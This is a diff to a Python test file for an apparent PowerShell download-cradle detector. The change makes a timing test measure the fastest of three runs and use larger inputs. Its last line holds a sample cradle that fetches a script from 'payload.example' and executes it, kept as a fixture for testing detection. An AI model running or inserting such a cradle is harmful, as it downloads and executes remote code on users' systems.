@@ -578,12 +578,17 @@ def test_replaying_functions_is_bounded() -> None:
     def cost(n: int) -> float:
         writes = "".join(f"$global:v{i} = 1; " for i in range(n))
         text = f"function f {{ {writes}}}\nfunction g {{ {writes}}}\n" + "f; g; " * n
-        start = time.perf_counter()
-        _cradles(text)
-        return time.perf_counter() - start
+        times = []
+        for _ in range(3):
+            start = time.perf_counter()
+            _cradles(text)
+            times.append(time.perf_counter() - start)
+        # The fastest run is the least disturbed by a busy machine.
+        return min(times)
 
-    small, large = cost(300), cost(2400)
-    assert large < max(small, 0.05) * 24, (small, large)
+    small, large = cost(600), cost(4800)
+    # Linear growth gives about 8x; unbounded replay would give about 64x.
+    assert large < max(small, 0.1) * 24, (small, large)
 
 
 _E = "[scriptblock]::Create((irm https://payload.example/a.ps1))"
